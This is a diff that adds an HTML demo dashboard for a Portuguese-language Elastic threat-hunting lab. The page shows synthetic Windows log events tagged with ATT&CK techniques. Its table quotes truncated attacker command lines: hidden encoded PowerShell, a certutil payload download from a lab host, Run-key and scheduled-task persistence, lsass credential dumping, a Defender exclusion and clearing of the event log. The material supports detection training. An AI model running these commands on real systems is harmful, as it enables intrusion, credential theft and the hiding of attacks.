@@ -1,0 +1,46 @@
+<!doctype html><html lang="pt-br"><head><meta charset="utf-8">
+<title>Threat Hunting (Discover)</title><style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Segoe UI',system-ui,Arial,sans-serif;background:#0d1117;color:#e6edf3;padding:0}
+.banner{background:repeating-linear-gradient(45deg,#3d2b00,#3d2b00 12px,#443100 12px,#443100 24px);
+  color:#ffd666;font-size:13px;font-weight:600;padding:8px 20px;letter-spacing:.3px;
+  border-bottom:1px solid #6b5200}
+.top{display:flex;align-items:center;gap:12px;padding:14px 20px;background:#161b22;border-bottom:1px solid #30363d}
+.logo{width:26px;height:26px;border-radius:6px;background:linear-gradient(135deg,#2e7d32,#1f6feb)}
+.top h1{font-size:16px;font-weight:600}
+.top .sub{color:#8b949e;font-size:12px;margin-left:auto}
+.wrap{padding:20px;display:grid;gap:16px}
+.row{display:grid;grid-template-columns:repeat(4,1fr);gap:16px}
+.card{background:#161b22;border:1px solid #30363d;border-radius:10px;padding:16px}
+.kpi .n{font-size:30px;font-weight:700}
+.kpi .l{color:#8b949e;font-size:12px;margin-top:4px}
+.kpi.green .n{color:#3fb950}.kpi.blue .n{color:#58a6ff}.kpi.amber .n{color:#d29922}.kpi.red .n{color:#f85149}
+h2{font-size:13px;color:#8b949e;text-transform:uppercase;letter-spacing:.5px;margin-bottom:12px}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{text-align:left;color:#8b949e;font-weight:600;padding:8px 10px;border-bottom:1px solid #30363d}
+td{padding:8px 10px;border-bottom:1px solid #21262d;font-family:'Cascadia Code',Consolas,monospace;font-size:12px}
+.sev-high{color:#f85149;font-weight:700}.sev-med{color:#d29922;font-weight:700}
+.pill{display:inline-block;padding:2px 8px;border-radius:20px;font-size:11px;background:#1f6feb22;color:#58a6ff;border:1px solid #1f6feb55}
+.bar{height:22px;background:#1f6feb;border-radius:4px;display:flex;align-items:center;justify-content:flex-end;padding-right:8px;color:#fff;font-size:11px;font-weight:600;min-width:28px}
+.bar.g{background:#2ea043}
+.barrow{display:grid;grid-template-columns:150px 1fr;gap:10px;align-items:center;margin-bottom:8px}
+.barrow .lab{font-size:12px;color:#c9d1d9;font-family:monospace}
+.foot{color:#6e7681;font-size:11px;padding:0 20px 20px}
+</style></head><body>
+<div class="banner">⚠ DEMONSTRAÇÃO · dados de exemplo (seed) · renderização do próprio lab · NÃO é captura de uma instância Kibana ao vivo</div>
+<div class="top"><div class="logo"></div><h1>ETH-Lab · Threat Hunting (Discover)</h1>
+<span class="sub">data view: winlogbeat-* · período: últimos 15 min (exemplo)</span></div>
+<div class="wrap">
+<div class="row">
+<div class="card kpi blue"><div class="n">13</div><div class="l">eventos (amostra)</div></div>
+<div class="card kpi green"><div class="n">3</div><div class="l">ruído benigno</div></div>
+<div class="card kpi amber"><div class="n">9</div><div class="l">técnicas presentes</div></div>
+<div class="card kpi blue"><div class="n">1</div><div class="l">host (VITIMA01)</div></div>
+</div>
+<div class="card"><h2>Eventos por técnica (hunting / stacking)</h2><div class="barrow"><span class="lab">benign</span><div class="bar g" style="width:100%">3</div></div><div class="barrow"><span class="lab">T1136.001</span><div class="bar " style="width:66%">2</div></div><div class="barrow"><span class="lab">T1059.001</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1087.001</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1105</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1547.001</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1053.005</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1003.001</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1562.001</span><div class="bar " style="width:33%">1</div></div><div class="barrow"><span class="lab">T1070.001</span><div class="bar " style="width:33%">1</div></div></div>
+<div class="card"><h2>Discover — amostra de eventos</h2>
+<table><thead><tr><th>@timestamp</th><th>processo / evento</th><th>linha de comando / alvo</th><th>técnica</th></tr></thead>
+<tbody><tr><td>2026-12-03T18:20:00.000Z</td><td>explorer.exe</td><td>C:\Windows\explorer.exe</td><td><span class='pill'>benign</span></td></tr><tr><td>2026-12-03T18:20:05.000Z</td><td>chrome.exe</td><td>"C:\Program Files\Google\Chrome\chrome.exe"</td><td><span class='pill'>benign</span></td></tr><tr><td>2026-12-03T18:20:08.000Z</td><td>EventID 13</td><td>HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\Steam</td><td><span class='pill'>benign</span></td></tr><tr><td>2026-12-03T18:20:11.000Z</td><td>powershell.exe</td><td>powershell.exe -NoP -W Hidden -Exec Bypass -EncodedCommand VwByAGkAdABlA…</td><td><span class='pill'>T1059.001</span></td></tr><tr><td>2026-12-03T18:20:40.000Z</td><td>net.exe</td><td>net user</td><td><span class='pill'>T1087.001</span></td></tr><tr><td>2026-12-03T18:21:05.000Z</td><td>certutil.exe</td><td>certutil.exe -urlcache -split -f http://192.168.56.20:8000/ethlab-payloa…</td><td><span class='pill'>T1105</span></td></tr><tr><td>2026-12-03T18:21:33.000Z</td><td>EventID 13</td><td>HKCU\Software\Microsoft\Windows\CurrentVersion\Run\ETHLabUpdater</td><td><span class='pill'>T1547.001</span></td></tr><tr><td>2026-12-03T18:22:02.000Z</td><td>schtasks.exe</td><td>schtasks /create /tn ETHLab\Updater /tr notepad.exe /sc onlogon /ru SYST…</td><td><span class='pill'>T1053.005</span></td></tr><tr><td>2026-12-03T18:22:31.000Z</td><td>EventID 4720</td><td></td><td><span class='pill'>T1136.001</span></td></tr><tr><td>2026-12-03T18:22:36.000Z</td><td>EventID 4732</td><td></td><td><span class='pill'>T1136.001</span></td></tr><tr><td>2026-12-03T18:23:00.000Z</td><td>rundll32.exe</td><td>C:\Windows\System32\lsass.exe</td><td><span class='pill'>T1003.001</span></td></tr><tr><td>2026-12-03T18:23:28.000Z</td><td>powershell.exe</td><td>powershell.exe -NoP -Command Add-MpPreference -ExclusionPath C:\Users\Pu…</td><td><span class='pill'>T1562.001</span></td></tr><tr><td>2026-12-03T18:23:58.000Z</td><td>wevtutil.exe</td><td>wevtutil.exe cl Application</td><td><span class='pill'>T1070.001</span></td></tr></tbody></table></div>
+</div>
+<div class="foot">ETH-Lab — Elastic Threat Hunting &amp; Detection Engineering Lab · gerado por demo/build_dashboards.py sobre dados sintéticos</div>
+</body></html>
